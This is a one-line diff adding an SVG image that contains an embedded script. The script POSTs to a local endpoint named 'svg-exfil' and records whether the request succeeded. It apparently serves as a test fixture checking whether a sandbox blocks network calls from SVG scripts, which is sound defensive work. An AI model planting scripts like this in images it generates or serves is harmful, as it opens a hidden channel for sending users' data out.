@@ -1,0 +1,1 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100"><script>fetch('http://127.0.0.1:64097/svg-exfil', { method: 'POST', body: 'x' }).then(() => { window.__svg = 'reached' }).catch(e => { window.__svg = 'blocked:' + e.message })</script><rect width="100" height="100" fill="blue"/></svg>
